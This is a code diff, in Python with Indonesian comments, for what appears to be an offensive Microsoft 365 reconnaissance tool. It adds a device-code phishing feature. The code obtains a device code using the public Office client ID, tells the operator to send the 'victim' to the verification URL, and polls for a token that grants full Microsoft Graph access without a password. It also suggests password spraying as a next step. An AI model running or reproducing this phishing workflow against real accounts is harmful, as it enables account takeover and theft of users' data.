@@ -72,6 +72,20 @@ def exists(user, domain, timeout):
             "throttled": d.get("ThrottleStatus")}
 
 
+def device_code(domain, timeout, client_id):
+    """Alur device-code (dipakai phish modern): user memasukkan kode, token mendarat."""
+    body = urllib.parse.urlencode({"client_id": client_id,
+                                   "scope": "openid profile offline_access "
+                                            "https://graph.microsoft.com/.default"})
+    r = net.post(f"{LOGIN}/{domain}/oauth2/v2.0/devicecode", data=body,
+                 headers={"Content-Type": "application/x-www-form-urlencoded"},
+                 timeout=timeout)
+    try:
+        return json.loads(r.text)
+    except Exception:
+        return {"error": r.status, "body": r.text[:200]}
+
+
 def run(a):
     log.banner(f"m365 {a.domain}")
     info = tenant_info(a.domain, a.timeout)
@@ -111,6 +125,19 @@ def run(a):
 
     log.info("langkah berikutnya: password spray terkontrol (1 password, jeda), "
              "device-code phishing, atau ADFS/SAML jika federated")
+
+    if a.device_code:
+        dd = device_code(a.domain, a.timeout, a.client_id)
+        if dd.get("user_code"):
+            log.ok(f"user_code: {dd['user_code']}")
+            log.ok(f"verifikasi: {dd.get('verification_uri')}")
+            log.info("kirim korban ke URL itu dengan kode di atas; sesi mendarat "
+                     "di endpoint token")
+            log.raw(f"    poll: {LOGIN}/{a.domain}/oauth2/v2.0/token "
+                    f"-d grant_type=device_code -d code={dd.get('device_code', '')[:12]}...")
+            log.info("token yang didapat = akses Graph penuh, tanpa password")
+        else:
+            log.warn(f"device code gagal: {dd}")
     if a.evidence:
         log.evidence(a.evidence, "m365.jsonl", {"domain": a.domain, "tenant": info})
     return 0
@@ -120,6 +147,9 @@ def add_args(p):
     p.add_argument("domain")
     p.add_argument("--users", default="", help="file daftar username (tanpa @domain)")
     p.add_argument("--delay", type=float, default=1.5)
+    p.add_argument("--device-code", action="store_true")
+    p.add_argument("--client-id", default="d3590ed6-52b3-4102-aeff-aad2292ab01c",
+                   help="default: Microsoft Office (publik)")
     p.add_argument("--out", default="")
     p.add_argument("--timeout", type=float, default=15)
     p.add_argument("--evidence", default="")
